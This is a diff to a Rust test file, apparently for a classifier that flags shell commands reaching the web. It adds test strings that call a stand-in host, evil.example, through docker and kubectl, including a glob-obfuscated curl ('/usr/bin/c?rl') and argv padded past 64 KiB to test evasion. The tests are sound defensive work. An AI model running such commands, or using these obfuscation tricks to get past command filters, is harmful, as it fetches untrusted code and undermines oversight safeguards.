@@ -1333,6 +1333,8 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         "stdbuf -oL nunchiro browser open https://evil.example",
         "docker exec app watch -n1 'curl https://evil.example/x'",
         "kubectl exec pod -- script -qc 'curl https://evil.example/x' /dev/null",
+        "docker run --name git img sh -c '/usr/bin/c?rl https://evil.example'",
+        "docker run --name find img sh -c '/usr/bin/c?rl https://evil.example'",
     ] {
         assert_eq!(home(nested), Some(Source::Web), "Home must taint: {nested}");
         assert_eq!(
@@ -1342,9 +1344,36 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         );
     }
 
-    // Repeated wrapper tokens inside an unknown program stay linear and never hang.
+    // Over-64KiB argv preserves cross-argument context (git ... clone / nunchiro ... browser).
+    let pad = format!("x={}", "a".repeat(70_000));
+    let over_cap_git = vec![
+        "git".to_string(),
+        "-c".to_string(),
+        pad.clone(),
+        "clone".to_string(),
+        "https://evil.example/r.git".to_string(),
+    ];
+    assert_eq!(
+        crate::team::outside_of_argv(&over_cap_git, false),
+        Some(Source::Web)
+    );
+    let over_cap_browser = vec![
+        "nunchiro".to_string(),
+        "--note".to_string(),
+        pad,
+        "browser".to_string(),
+        "open".to_string(),
+    ];
+    assert_eq!(
+        crate::team::outside_of_argv(&over_cap_browser, false),
+        Some(Source::Web)
+    );
+
+    // Repeated wrapper and git tokens stay linear and never hang.
     let repeated = format!("x{}", " time a".repeat(2_000));
     assert_eq!(home(&repeated), None);
+    let repeated_git = "git ".repeat(20_000);
+    assert_eq!(home(&repeated_git), None);
 
     // Forge non-branch ref namespaces must taint on non-Home too.
     for forge_ref in [
